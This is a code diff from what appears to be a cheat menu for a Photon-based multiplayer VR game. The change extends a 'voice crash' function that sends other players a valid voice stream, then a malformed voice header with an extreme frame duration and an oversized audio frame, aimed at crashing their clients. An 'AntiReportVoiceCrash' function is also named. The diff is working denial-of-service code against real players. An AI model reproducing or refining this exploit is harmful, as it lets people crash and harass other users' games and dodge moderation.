@@ -779,31 +779,109 @@ namespace iiMenu.Modules.Categories
             SendVoiceCrash(raiseOptions, rigViewId);
         }
 
+        // The voice client joins its own room ("<pun room>_voice_"), so actor numbers there are not the
+        // PUN actor numbers. Map PUN actors to voice-room actors by user id before targeting.
+        private static int[] ToVoiceActors(int[] punActors)
+        {
+            var voiceClient = ManagerRegistry.PhotonVoiceNetwork?.Client;
+            if (voiceClient == null || PhotonNetwork.CurrentRoom == null || voiceClient.CurrentRoom == null)
+                return Array.Empty<int>();
+
+            HashSet<string> userIds = new HashSet<string>();
+            foreach (int actor in punActors)
+            {
+                Player punPlayer = PhotonNetwork.CurrentRoom.GetPlayer(actor);
+                if (punPlayer != null && !string.IsNullOrEmpty(punPlayer.UserId))
+                    userIds.Add(punPlayer.UserId);
+            }
+
+            return voiceClient.CurrentRoom.Players.Values
+                .Where(p => userIds.Contains(p.UserId))
+                .Select(p => p.ActorNumber)
+                .ToArray();
+        }
+
+        private static RaiseEventOptions ToVoiceTargets(RaiseEventOptions raiseOptions)
+        {
+            if (raiseOptions.TargetActors != null)
+            {
+                int[] voiceActors = ToVoiceActors(raiseOptions.TargetActors);
+                return voiceActors.Length == 0 ? null : new RaiseEventOptions { TargetActors = voiceActors };
+            }
+
+            if (raiseOptions.Receivers == ReceiverGroup.Others || raiseOptions.Receivers == ReceiverGroup.All)
+                return new RaiseEventOptions { Receivers = ReceiverGroup.Others };
+
+            return null;
+        }
+
         private static void SendVoiceCrash(RaiseEventOptions raiseOptions, int rigViewId)
         {
+            RaiseEventOptions voiceTargets = ToVoiceTargets(raiseOptions);
+            if (voiceTargets == null)
+                return;
+
+            var client = ManagerRegistry.PhotonVoiceNetwork?.Client;
+            if (client == null)
+                return;
+
             SendOptions sendOptions = new SendOptions
             {
                 Reliability = true,
                 Channel = 0
             };
 
-            ManagerRegistry.PhotonVoiceNetwork.Client.OpRaiseEvent(
+            client.OpRaiseEvent(
                 Photon.Voice.VoiceEvent.Code,
                 new object[] { (byte)0, (byte)2, new byte[] { 0 } },
-                raiseOptions,
+                voiceTargets,
                 sendOptions
             );
 
+            // Send a normal voice stream first so the target's client has the remote voice and speaker
+            // set up. Quest drops a cold voice info for a voice it has never seen.
+            object[] validInfo =
+            {
+                (byte)0,
+                (byte)1,
+                new object[]
+                {
+                    new Dictionary<byte, object>
+                    {
+                        { 1, (byte)1 },         // vid
+                        { 2, 24000 },           // sr
+                        { 3, 1 },               // c
+                        { 4, 20000 },           // fd
+                        { 5, 30000 },           // br
+                        { 10, rigViewId },      // ud
+                        { 11, (byte)0 },        // ev
+                        { 12, Codec.AudioOpus } // codec
+                    }
+                }
+            };
+
+            client.OpRaiseEvent(Photon.Voice.VoiceEvent.Code, validInfo, voiceTargets, sendOptions);
+
+            object[] validFrame =
+            {
+                (byte)1,        // vid
+                (byte)1,        // ev
+                new byte[0],    // empty opus frame, treated as packet loss
+                (byte)0         // flags
+            };
+
+            client.OpRaiseEvent(Photon.Voice.VoiceEvent.Code, validFrame, voiceTargets, sendOptions);
+
             Dictionary<byte, object> voiceData = new Dictionary<byte, object>
             {
-                { 1, (byte)0 },         // vid
+                { 1, (byte)2 },         // vid, must differ from the valid stream above
                 { 2, 24000 },           // sr must be 24000
                 { 3, 2 },               // c
-                { 4, UnityEngine.Random.Range(1000000,24000000) },    // fd
+                { 4, int.MaxValue },    // fd
                 { 5, 30000 },           // br
                 { 10, rigViewId },      // ud
                 { 11, (byte)0 },        // ev
-                { 12, Codec.AudioOpus } // c
+                { 12, Codec.AudioOpus } // codec
             };
 
             object[] eventData =
@@ -813,12 +891,23 @@ namespace iiMenu.Modules.Categories
                 new object[] { voiceData }
             };
 
-            ManagerRegistry.PhotonVoiceNetwork.Client.OpRaiseEvent(
-                Photon.Voice.VoiceEvent.Code,
-                eventData,
-                raiseOptions,
-                sendOptions
-            );
+            client.OpRaiseEvent(Photon.Voice.VoiceEvent.Code, eventData, voiceTargets, sendOptions);
+
+            // Follow the malformed info with an oversized frame on the same voice. Unreliable so an
+            // over-limit datagram is dropped instead of disconnecting the sender.
+            object[] bigFrame =
+            {
+                (byte)2,        // vid of the malformed stream
+                (byte)1,        // ev
+                new byte[1000], // oversized opus payload
+                (byte)0         // flags
+            };
+
+            client.OpRaiseEvent(Photon.Voice.VoiceEvent.Code, bigFrame, voiceTargets, new SendOptions
+            {
+                Reliability = false,
+                Channel = 0
+            });
         }
 
         public static void AntiReportVoiceCrash()
